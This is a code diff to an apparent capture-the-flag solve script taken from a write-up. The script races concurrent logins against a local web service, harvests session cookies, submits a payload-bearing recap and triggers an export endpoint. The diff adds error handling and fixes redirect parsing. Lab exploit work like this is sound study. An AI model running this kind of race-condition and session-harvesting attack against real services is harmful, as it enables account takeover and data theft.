@@ -9,7 +9,7 @@ Straight from miauzxw's writeup:
 
 Usage: python3 race_and_export.py http://127.0.0.1:6015
 """
-import sys, threading, time, json, urllib.request, urllib.parse, http.cookiejar
+import sys, threading, time, json, urllib.request, urllib.parse, urllib.error, http.cookiejar
 
 BASE = sys.argv[1] if len(sys.argv) > 1 else "http://127.0.0.1:6015"
 name = sys.argv[2] if len(sys.argv) > 2 else "race" + str(int(time.time()))
@@ -27,11 +27,15 @@ def login(delay):
             data=json.dumps({"email": email, "password": pw}).encode(),
             headers={"Content-Type": "application/json"}), timeout=8).read()
     t = round(time.time() - t0, 3)
-    r = op.open(urllib.request.Request(BASE + "/api/v1/recaps/snapshot",
-            data=json.dumps({"recapId": 1}).encode(),
-            headers={"Content-Type": "application/json"}), timeout=8).read()
+    try:
+        r = op.open(urllib.request.Request(BASE + "/api/v1/recaps/snapshot",
+                data=json.dumps({"recapId": 1}).encode(),
+                headers={"Content-Type": "application/json"}), timeout=8).read()
+        body = r.decode()
+    except urllib.error.HTTPError as e:
+        body = f"HTTP {e.code}"
     cookie = next((c.value for c in cj if c.name == "wv_session"), "")
-    out.append((t, r.decode(), cookie))
+    out.append((t, body, cookie))
 
 threads = [threading.Thread(target=login, args=(d,)) for d in [i/10 for i in range(1, 9)]]
 t0 = time.time()
@@ -57,8 +61,8 @@ cj = http.cookiejar.CookieJar(); cj.set_cookie(http.cookiejar.Cookie(0, 'wv_sess
 op = urllib.request.build_opener(urllib.request.HTTPCookieProcessor(cj))
 r = op.open(urllib.request.Request(BASE + "/recaps",
         data=urllib.parse.urlencode({"title": "Late night loops", "description": payload}).encode()), timeout=8)
-loc = r.headers.get("Location", "")
-rid = loc.rsplit("/", 1)[-1]
+loc = r.geturl()          # urllib follows the 302 to /recaps/<id>
+rid = loc.rstrip("/").rsplit("/", 1)[-1]
 print("recap id:", rid)
 res = op.open(urllib.request.Request(BASE + "/api/v1/recaps/export",
         data=json.dumps({"recapId": int(rid)}).encode(),
